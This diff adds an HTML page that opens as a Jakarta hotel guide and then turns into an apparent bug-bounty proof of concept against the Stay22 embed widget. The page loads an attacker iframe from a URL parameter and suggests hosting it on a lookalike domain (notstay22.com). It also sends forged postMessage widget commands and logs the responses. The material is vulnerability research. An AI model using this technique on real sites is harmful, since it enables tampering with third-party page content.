@@ -1,0 +1,52 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8">
+<title>Best Hotels in Jakarta: Where to Stay in 2026</title></head>
+<body>
+<article>
+<h1>Best Hotels in Jakarta: Where to Stay in 2026</h1>
+<p>Jakarta is a huge city and choosing the right neighbourhood matters more than the hotel brand. Most first time visitors stay around Thamrin and Sudirman, the central business district, because the MRT, the airport train connection at BNI City, and the main shopping malls are all within a short walk. Hotels here range from budget business properties to five star towers with rooftop pools, and prices drop noticeably on weekends when business travellers leave the city.</p>
+<p>If you prefer old town charm, Kota Tua and Glodok offer colonial buildings, museums, and some of the best street food in the capital. The trade off is traffic: crossing the city at rush hour can take well over an hour, so plan your sightseeing around the area where you sleep. Travellers who need the airport early often pick a hotel near Gambir station or along the toll road to Soekarno Hatta instead.</p>
+<p>For a first trip we recommend three nights near Thamrin, a day trip to Kota Tua by TransJakarta bus, and an evening in Kemang or Senopati for restaurants. Booking platforms like <a href="https://www.booking.com/searchresults.html?ss=Jakarta">Booking.com Jakarta</a> and <a href="https://www.expedia.com/Hotel-Search?destination=Jakarta">Expedia Jakarta</a> list most properties with free cancellation, so compare the final price including tax before you commit to a room.</p>
+<p>Families usually want a pool and connecting rooms, while solo travellers care about a desk, fast wifi, and a gym that opens early. Whatever your style, check the distance to the nearest MRT or KRL station, because a cheap room far from transit quickly becomes expensive once you add daily ride hailing fares across this sprawling capital city.</p>
+
+<h2>Map widget (letmeallez placeholder, target pocwidget1)</h2>
+<div class="stay22-embed-widget" data-props='{"id":"pocwidget1","address":"Jakarta, Indonesia"}'></div>
+
+<h2>Map iframe embed (visual control)</h2>
+<iframe id="stay22-widget" src="https://www.stay22.com/embed/gm?aid=bugbountybelskiraizo&amp;address=Jakarta%2C%20Indonesia&amp;campaign=bugbounty_test" width="100%" height="420" frameborder="0" loading="lazy"></iframe>
+</article>
+
+<h2>PoC controls</h2>
+<p>Attacker sender iframe loads only when ?attacker=&lt;url&gt; is present. Host poc-sender.html on a domain ending in stay22.com (for example notstay22.com), then open this page with ?attacker=https://notstay22.com/poc-sender.html</p>
+<button id="probe-local">Probe same-origin (control, must FAIL)</button>
+<button id="snap">Snapshot now</button>
+<div id="attacker-slot"></div>
+<pre id="log" style="white-space:pre-wrap;border:1px solid #888;padding:10px">mulai
+</pre>
+<script>
+var L=document.getElementById('log');
+function log(x){L.textContent+=new Date().toISOString()+' '+x+'\n'}
+log('url='+location.href);
+addEventListener('message',function(e){var d;try{d=JSON.stringify(e.data)}catch(_){d=String(e.data)}log('MESSAGE origin='+e.origin+' data='+String(d).slice(0,500))});
+function snap(tag){
+  var refs={},p=window.Stay22&&window.Stay22.params;
+  try{var r=window.Stay22.cache.page.widgets.refs;Object.keys(r).forEach(function(k){refs[k]={tag:r[k].tagName,cls:r[k].className,style:r[k].getAttribute('style'),html:r[k].innerHTML.slice(0,200)}})}catch(e){refs='ERR '+e}
+  var ifr=[].map.call(document.querySelectorAll('iframe'),function(f){return{id:f.id,cls:f.className,src:(f.src||'').slice(0,160),style:f.getAttribute('style')}});
+  log(tag+' aid='+(p&&p.aid)+' inlineWidgets='+(p&&p.inline&&p.inline.widgets&&p.inline.widgets.enabled)+' isActive='+(p&&p.isActive));
+  log(tag+' refs='+JSON.stringify(refs));
+  log(tag+' iframes='+JSON.stringify(ifr));
+  log(tag+' placeholders='+document.getElementsByClassName('stay22-embed-widget').length);
+}
+document.getElementById('snap').onclick=function(){snap('manual')};
+document.getElementById('probe-local').onclick=function(){
+  var msgs=[{action:'widget-setStyle',payload:{widgetId:'pocwidget1',params:[{key:'outline',value:'5px solid red'},{key:'opacity',value:'0.5'}]}},
+            {action:'widget-publishContent',payload:{force:true}}];
+  msgs.forEach(function(m){log('SEND same-origin '+JSON.stringify(m));postMessage(m,'*')});
+  setTimeout(function(){snap('after-local-probe')},1500);
+};
+var atk=new URLSearchParams(location.search).get('attacker');
+if(atk){var f=document.createElement('iframe');f.id='attacker';f.src=atk;f.width='320';f.height='120';document.getElementById('attacker-slot').appendChild(f);log('attacker iframe src='+atk)}
+[1000,3000,6000,10000].forEach(function(t){setTimeout(function(){snap('t'+t)},t)});
+</script>
+<script>(function(s,t,a,y,twenty,two){s.Stay22=s.Stay22||{};s.Stay22.params={lmaID:'6b20ef1619c765b66f93854d'};s.Stay22.params.lmaVersion='3.16';twenty=t.createElement(a);twenty.async=1;twenty.src=y;two=t.getElementsByTagName(a)[0];two.parentNode.insertBefore(twenty,two)})(window,document,'script','https://lma.stay22.com/letmeallez.js');</script>
+</body></html>
